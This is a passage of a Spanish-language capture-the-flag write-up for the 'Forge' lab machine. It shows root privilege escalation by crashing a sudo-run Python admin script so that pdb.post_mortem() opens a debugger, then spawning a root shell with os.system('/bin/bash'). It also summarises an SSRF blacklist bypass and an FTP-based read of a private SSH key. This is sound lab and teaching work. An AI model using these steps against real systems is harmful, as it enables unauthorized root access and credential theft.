+</span></span><span style="display:flex;"><span>    print(<span style="color:#79c0ff">f</span><span style="color:#a5d6ff">&#39;Listening on localhost:</span><span style="color:#a5d6ff">{</span>port<span style="color:#a5d6ff">}</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>    (clientsock, addr) <span style="color:#ff7b72;font-weight:bold">=</span> sock<span style="color:#ff7b72;font-weight:bold">.</span>accept()
+</span></span><span style="display:flex;"><span>    clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;Enter the secret passsword: &#39;</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">if</span> clientsock<span style="color:#ff7b72;font-weight:bold">.</span>recv(<span style="color:#a5d6ff">1024</span>)<span style="color:#ff7b72;font-weight:bold">.</span>strip()<span style="color:#ff7b72;font-weight:bold">.</span>decode() <span style="color:#ff7b72;font-weight:bold">!=</span> <span style="color:#a5d6ff">&#39;secretadminpassword&#39;</span>:
+</span></span><span style="display:flex;"><span>        clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;Wrong password!</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72">else</span>:
+</span></span><span style="display:flex;"><span>        clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;Welcome admin!</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">while</span> <span style="color:#79c0ff">True</span>:
+</span></span><span style="display:flex;"><span>            clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">What do you wanna do: </span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>            clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;[1] View processes</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>            clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;[2] View free memory</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>            clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;[3] View listening sockets</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>            clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;[4] Quit</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>            option <span style="color:#ff7b72;font-weight:bold">=</span> int(clientsock<span style="color:#ff7b72;font-weight:bold">.</span>recv(<span style="color:#a5d6ff">1024</span>)<span style="color:#ff7b72;font-weight:bold">.</span>strip())
+</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">if</span> option <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">1</span>:
+</span></span><span style="display:flex;"><span>                clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(subprocess<span style="color:#ff7b72;font-weight:bold">.</span>getoutput(<span style="color:#a5d6ff">&#39;ps aux&#39;</span>)<span style="color:#ff7b72;font-weight:bold">.</span>encode())
+</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">elif</span> option <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">2</span>:
+</span></span><span style="display:flex;"><span>                clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(subprocess<span style="color:#ff7b72;font-weight:bold">.</span>getoutput(<span style="color:#a5d6ff">&#39;df&#39;</span>)<span style="color:#ff7b72;font-weight:bold">.</span>encode())
+</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">elif</span> option <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">3</span>:
+</span></span><span style="display:flex;"><span>                clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(subprocess<span style="color:#ff7b72;font-weight:bold">.</span>getoutput(<span style="color:#a5d6ff">&#39;ss -lnt&#39;</span>)<span style="color:#ff7b72;font-weight:bold">.</span>encode())
+</span></span><span style="display:flex;"><span>            <span style="color:#ff7b72">elif</span> option <span style="color:#ff7b72;font-weight:bold">==</span> <span style="color:#a5d6ff">4</span>:
+</span></span><span style="display:flex;"><span>                clientsock<span style="color:#ff7b72;font-weight:bold">.</span>send(<span style="color:#79c0ff">b</span><span style="color:#a5d6ff">&#39;Bye</span><span style="color:#79c0ff">\n</span><span style="color:#a5d6ff">&#39;</span>)
+</span></span><span style="display:flex;"><span>                <span style="color:#ff7b72">break</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">except</span> <span style="color:#f0883e;font-weight:bold">Exception</span> <span style="color:#ff7b72">as</span> e:
+</span></span><span style="display:flex;"><span>    print(e)
+</span></span><span style="display:flex;"><span>    pdb<span style="color:#ff7b72;font-weight:bold">.</span>post_mortem(e<span style="color:#ff7b72;font-weight:bold">.</span>__traceback__)
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">finally</span>:
+</span></span><span style="display:flex;"><span>    quit()
+</span></span></code></pre></div><p>El script inicia un servicio TCP en <code>localhost</code> utilizando un puerto aleatorio y solicita una contraseña para permitir el acceso a un menú de administración. Si la autenticación es correcta, permite consultar información del sistema, como los procesos activos, el espacio en disco y los puertos en escucha.</p>
+<p>El punto crítico está en el manejo de excepciones:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">except</span> <span style="color:#f0883e;font-weight:bold">Exception</span> <span style="color:#ff7b72">as</span> e:
+</span></span><span style="display:flex;"><span>    print(e)
+</span></span><span style="display:flex;"><span>    pdb<span style="color:#ff7b72;font-weight:bold">.</span>post_mortem(e<span style="color:#ff7b72;font-weight:bold">.</span>__traceback__)
+</span></span></code></pre></div><p>La función <code>pdb.post_mortem()</code> inicia el depurador interactivo de Python cuando ocurre una excepción. Esto representa un riesgo de seguridad, ya que el depurador permite inspeccionar variables y ejecutar instrucciones de Python dentro del contexto del proceso. Dado que el script puede ejecutarse mediante <code>sudo</code> con privilegios de <code>root</code>, una excepción que active el depurador puede convertirse en una vía directa de ejecución de comandos con dichos privilegios.</p>
+<h2 id="explotación-de-pdbpost_mortem">
+  Explotación de <code>pdb.post_mortem()</code>
+  <a class="heading-link" href="#explotaci%c3%b3n-de-pdbpost_mortem">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Para explotar esta falla de diseño, primero ejecutamos el script con <code>sudo</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>user@forge:~$ sudo /usr/bin/python3 /opt/remote-manage.py
+</span></span><span style="display:flex;"><span>Listening on localhost:63752
+</span></span></code></pre></div><p>Desde otra consola nos conectamos al puerto que se abrió, y utilizamos la contraseña <code>secretadminpassword</code>, visible en el propio script:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc localhost <span style="color:#a5d6ff">63752</span>
+</span></span><span style="display:flex;"><span>Enter the secret passsword: secretadminpassword
+</span></span><span style="display:flex;"><span>Welcome admin!
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>What <span style="color:#ff7b72">do</span> you wanna <span style="color:#ff7b72">do</span>: 
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>1<span style="color:#ff7b72;font-weight:bold">]</span> View processes
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>2<span style="color:#ff7b72;font-weight:bold">]</span> View free memory
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>3<span style="color:#ff7b72;font-weight:bold">]</span> View listening sockets
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>4<span style="color:#ff7b72;font-weight:bold">]</span> Quit
+</span></span></code></pre></div><p>Si en lugar de un valor válido enviamos una cadena de texto arbitraria, vemos que en la consola donde se ejecuta el script aparece el error correspondiente y se abre <code>Pdb</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>What <span style="color:#ff7b72">do</span> you wanna <span style="color:#ff7b72">do</span>: 
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>1<span style="color:#ff7b72;font-weight:bold">]</span> View processes
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>2<span style="color:#ff7b72;font-weight:bold">]</span> View free memory
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>3<span style="color:#ff7b72;font-weight:bold">]</span> View listening sockets
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>4<span style="color:#ff7b72;font-weight:bold">]</span> Quit
+</span></span><span style="display:flex;"><span>dsssfsfd
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>-----------------------------------------------------------------
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>user@forge:~$ sudo /usr/bin/python3 /opt/remote-manage.py
+</span></span><span style="display:flex;"><span>Listening on localhost:63752
+</span></span><span style="display:flex;"><span>invalid literal <span style="color:#ff7b72">for</span> int<span style="color:#ff7b72;font-weight:bold">()</span> with base 10: b<span style="color:#a5d6ff">&#39;dsssfsfd&#39;</span>
+</span></span><span style="display:flex;"><span>&gt; /opt/remote-manage.py<span style="color:#ff7b72;font-weight:bold">(</span>27<span style="color:#ff7b72;font-weight:bold">)</span>&lt;module&gt;<span style="color:#ff7b72;font-weight:bold">()</span>
+</span></span><span style="display:flex;"><span>-&gt; <span style="color:#79c0ff">option</span> <span style="color:#ff7b72;font-weight:bold">=</span> int<span style="color:#ff7b72;font-weight:bold">(</span>clientsock.recv<span style="color:#ff7b72;font-weight:bold">(</span>1024<span style="color:#ff7b72;font-weight:bold">)</span>.strip<span style="color:#ff7b72;font-weight:bold">())</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">(</span>Pdb<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span></code></pre></div><p>Desde ahí, importando la librería <code>os</code>, podemos ejecutar una consola <code>bash</code>, obtener acceso como <code>root</code> de forma directa y leer <code>root.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">(</span>Pdb<span style="color:#ff7b72;font-weight:bold">)</span> import os; os.system<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;/bin/bash&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>;
+</span></span><span style="display:flex;"><span>root@forge:/home/user# id
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">uid</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">gid</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">groups</span><span style="color:#ff7b72;font-weight:bold">=</span>0<span style="color:#ff7b72;font-weight:bold">(</span>root<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>root@forge:/home/user# cat /root/root.txt 
+</span></span><span style="display:flex;"><span>9bb7e5292e20d1c93e7f275a0b6836ec
+</span></span></code></pre></div><h1 id="conclusiones">
+  Conclusiones
+  <a class="heading-link" href="#conclusiones">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>En Forge, el punto de entrada es una funcionalidad de subida de imágenes vulnerable a SSRF: su filtro de dominios bloquea nombres exactos, pero puede evadirse alternando mayúsculas y minúsculas, lo que permite consultar un subdominio administrativo restringido a <code>localhost</code>. Dentro de ese panel se filtran credenciales FTP y la confirmación de que el mismo endpoint de subida acepta URLs con el esquema <code>ftp://</code>, lo que convierte el SSRF en un medio para leer archivos arbitrarios del sistema —primero <code>user.txt</code> y luego la clave SSH privada del usuario <code>user</code>— y obtener así acceso inicial por SSH.</p>
+<p>La escalada a <code>root</code> aprovecha un script administrativo ejecutable con <code>sudo</code> que, ante una entrada inesperada, lanza una excepción no controlada y abre el depurador <code>pdb.post_mortem()</code>. Esta herramienta de depuración, pensada para diagnóstico, termina ejecutándose con los mismos privilegios que el script, por lo que basta con importar el módulo <code>os</code> desde su consola interactiva para obtener una shell como <code>root</code>.</p>
+<p>En resumen, la máquina pone a prueba la detección de SSRF mediante bypasses de blacklist basados en mayúsculas, el abuso de protocolos no documentados (FTP) en una funcionalidad de subida remota, y el riesgo de dejar habilitado un depurador interactivo en código que se ejecuta con privilegios elevados.</p>
+
+      </div>
+
+
+      <footer>
+        <nav class="prevnext" aria-label="Más writeups">
+    <a class="prevnext-link prev" href="/posts/bountyhunter/">
+      <span class="prevnext-label">Writeup anterior</span>
+      <span class="prevnext-name">BountyHunter</span>
+      <span class="diff diff-easy">Easy</span>
+    </a>
+    <a class="prevnext-link next" href="/posts/shibboleth/">
+      <span class="prevnext-label">Writeup siguiente</span>
+      <span class="prevnext-name">Shibboleth</span>
+      <span class="diff diff-medium">Medium</span>
+    </a>
+  </nav>
+        
+
+<section class="see-also">
+  
+    
+    
+    
+  
+</section>
+
+
+        
+        
+        
+        
+        
+        
+        
+      </footer>
+    </article>
+    
+  <aside class="toc-side" aria-label="Contenido de la página">
+    <p class="toc-side-title">Contenido</p>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración">Enumeración</a>
+      <ul>
+        <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+        <li><a href="#enumeración-de-subdominios">Enumeración de subdominios</a></li>
+        <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+      </ul>
+    </li>
+    <li><a href="#server-side-request-forgery">Server Side Request Forgery</a>
+      <ul>
+        <li><a href="#identificación-del-filtro-de-dominios">Identificación del filtro de dominios</a></li>
+        <li><a href="#bypass-de-la-blacklist">Bypass de la blacklist</a></li>
+        <li><a href="#pivoteo-hacia-el-panel-administrativo">Pivoteo hacia el panel administrativo</a>
+          <ul>
+            <li><a href="#método-alternativo-de-bypass-redirección-vía-php">Método alternativo de bypass (redirección vía PHP)</a></li>
+          </ul>
+        </li>
+        <li><a href="#explotación-del-soporte-ftp-para-lectura-de-archivos">Explotación del soporte FTP para lectura de archivos</a></li>
+        <li><a href="#acceso-inicial-por-ssh">Acceso inicial por SSH</a></li>
+      </ul>
+    </li>
+    <li><a href="#escalada-de-privilegios">Escalada de Privilegios</a>
+      <ul>
+        <li><a href="#enumeración-de-permisos-sudo">Enumeración de permisos sudo</a></li>
+        <li><a href="#análisis-del-script-remote-managepy">Análisis del script <code>remote-manage.py</code></a></li>
+        <li><a href="#explotación-de-pdbpost_mortem">Explotación de <code>pdb.post_mortem()</code></a></li>
+      </ul>
+    </li>
+    <li><a href="#conclusiones">Conclusiones</a></li>
+  </ul>
+</nav>
+  </aside>
+   </div>
+
+    
+  </section>
+
+    </div>
+
+    <footer class="footer">
+  <section class="container">
+    ©
+    
+      2025 -
+    
+    2026
+     Celero0 
+    ·
+    
+    Desarrollado por <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> & <a href="https://github.com/luizdepra/hugo-coder/" target="_blank" rel="noopener">Coder</a>.
+    
+  </section>
+</footer>
+
+  </main>
+
+  
+
+  
+  
+  <script src="/js/coder.min.6ae284be93d2d19dad1f02b0039508d9aab3180a12a06dcc71b0b0ef7825a317.js" integrity="sha256-auKEvpPS0Z2tHwKwA5UI2aqzGAoSoG3McbCw73gloxc="></script>
+  
+
+  
+  
+  
+  <script src="/js/gestures.min.6cbd91590032e7f15addfe0af40403b55908afeef98fe1be098e196656366619.js" integrity="sha256-bL2RWQAy5/Fa3f4K9AQDtVkIr&#43;75j&#43;G&#43;CY4ZZlY2Zhk="></script>
+  
+  
+  
+  
+  <script src="/js/site.min.4a5972af674fffe01d78ff3f6e7c316e21f05f930e5ce976b71685fb2c238df3.js" integrity="sha256-Sllyr2dP/&#43;AdeP8/bnwxbiHwX5MOXOl2txaF&#43;ywjjfM="></script>
+  
+  
+
+  
+
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+</body>
+</html>
